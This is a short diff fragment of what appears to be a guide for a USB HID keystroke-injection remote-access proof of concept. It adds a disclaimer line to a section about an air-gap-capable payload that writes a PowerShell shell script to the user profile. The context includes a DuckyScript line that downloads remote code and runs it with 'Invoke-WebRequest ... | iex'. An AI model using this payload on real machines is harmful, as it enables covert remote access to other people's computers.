@@ -173,6 +173,8 @@ STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;HIDXShell
 ## 7. Embedding into an Air-Gap-Ready Payload
 Lets improve the Stage 1 Payload to execute on a Target that does not have internet access. This will achieve a fully air-gap capable payload. This will perform a simple cleanup at the beginning, write and save `win-hidshell.ps1` to the `%USERPROFILE%` directory and then calls the script via Powershell.
 
+_Disclaimer: This payload uses an outdated version of the POC and will be updated in the future. Functionality is still given._
+
 ```
 REM       HIDX_Stealth_Link_Remote_Access_PoC_Airgapped
 REM       Version 2.1
